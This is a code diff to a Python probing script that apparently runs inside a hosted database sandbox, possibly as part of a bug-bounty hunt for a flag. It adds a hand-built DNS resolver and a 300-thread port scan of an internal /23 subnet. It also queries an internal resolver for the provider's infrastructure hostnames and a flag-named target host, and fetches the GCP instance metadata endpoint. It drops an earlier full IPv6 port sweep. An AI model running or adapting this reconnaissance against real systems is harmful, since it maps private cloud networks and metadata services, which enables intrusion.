@@ -260,6 +260,86 @@ def ssh_verbose(addr, tmo=15):
         return "ERR:" + str(e)[:120]
 
 
+def dns_raw(server, name, qtype, tmo=3.0):
+    """Minimal DNS query over UDP; returns list of rdata strings or error."""
+    import struct as _st
+    tid = 0x1234
+    flags = 0x0100
+    hdr = _st.pack("!HHHHHH", tid, flags, 1, 0, 0, 0)
+    q = b"".join(bytes([len(p)]) + p.encode() for p in name.split(".")) + b"\x00"
+    q += _st.pack("!HH", qtype, 1)
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.settimeout(tmo)
+        s.sendto(hdr + q, (server, 53))
+        data, _ = s.recvfrom(4096)
+        s.close()
+    except Exception as e:
+        return "ERR:" + str(e)[:60]
+    if len(data) < 12:
+        return "SHORT"
+    rcode = _st.unpack("!H", data[2:4])[0] & 0xF
+    ancount = _st.unpack("!H", data[6:8])[0]
+    if rcode != 0:
+        return "rcode=%d" % rcode
+    # skip question section
+    off = 12
+    while off < len(data) and data[off] != 0:
+        off += 1 + data[off]
+    off += 5
+    out = []
+    for _ in range(ancount):
+        try:
+            # skip name (handle compression pointers)
+            while off < len(data):
+                ln = data[off]
+                if ln & 0xC0 == 0xC0:
+                    off += 2
+                    break
+                if ln == 0:
+                    off += 1
+                    break
+                off += 1 + ln
+            rtype, rclass, ttl, rdlen = _st.unpack("!HHIH", data[off:off + 10])
+            off += 10
+            rdata = data[off:off + rdlen]
+            off += rdlen
+            if rtype == 1 and rdlen == 4:
+                out.append(".".join(str(b) for b in rdata))
+            elif rtype == 28 and rdlen == 16:
+                out.append(socket.inet_ntop(socket.AF_INET6, rdata))
+            else:
+                out.append("type%d:%s" % (rtype, rdata.hex()[:40]))
+        except Exception as e:
+            out.append("parse_err:" + str(e)[:40])
+            break
+    return out
+
+
+def _local23_scan():
+    """Scan 10.132.0.0/23 on common ports; return only OPEN hits."""
+    import concurrent.futures as cf
+    import ipaddress
+    ports = [22, 80, 443, 5432, 8080, 8443, 9090, 18099, 12691, 12692]
+    hosts = [str(ip) for ip in ipaddress.ip_network("10.132.0.0/23").hosts()]
+    opens = {}
+    def one(args):
+        addr, p = args
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(0.5)
+            s.connect((addr, p))
+            s.close()
+            return addr, p
+        except Exception:
+            return None
+    with cf.ThreadPoolExecutor(max_workers=300) as ex:
+        for r in ex.map(one, [(h, p) for h in hosts for p in ports], chunksize=64):
+            if r:
+                opens.setdefault(r[0], []).append(r[1])
+    return opens
+
+
 def run_probe():
     try:
         import urllib.request as _u
@@ -305,9 +385,16 @@ def run_probe():
             "gw4_18099": tcp("10.132.0.1", 18099),
             "gw4_9090": tcp("10.132.0.1", 9090),
         },
-        "v11": {
-            "tgt_ula_full_1_65535": scan_range(TGT6, 1, 65535, workers=300, tmo=0.5),
-            "nc_ssh_verbose": {a: ssh_verbose(a) for a in hs.get("open", {}) if 22 in hs["open"][a]},
+        "v12": {
+            "dns_zone": {
+                "nc385_A": dns_raw("169.254.1.1", "nc-f2b727e8-cd64-527e-ac96-a4758e497715-385.aiven-application-infrastructure.aiven.local", 1),
+                "nc385_AAAA": dns_raw("169.254.1.1", "nc-f2b727e8-cd64-527e-ac96-a4758e497715-385.aiven-application-infrastructure.aiven.local", 28),
+                "zone_apex": dns_raw("169.254.1.1", "aiven-application-infrastructure.aiven.local", 1),
+                "target_i_A": dns_raw("169.254.1.1", "falcon-bug-bounty-flag-pgsql-dev-sandbox.i.aivencloud.com", 1),
+                "target_i_AAAA": dns_raw("169.254.1.1", "falcon-bug-bounty-flag-pgsql-dev-sandbox.i.aivencloud.com", 28),
+                "target_e_A": dns_raw("169.254.1.1", "falcon-bug-bounty-flag-pgsql-dev-sandbox.e.aivencloud.com", 1),
+            },
+            "local23_scan": _local23_scan(),
         },
         "meta": {
             "gcp_instance": http_get("http://169.254.169.254/computeMetadata/v1/instance/?recursive=false",
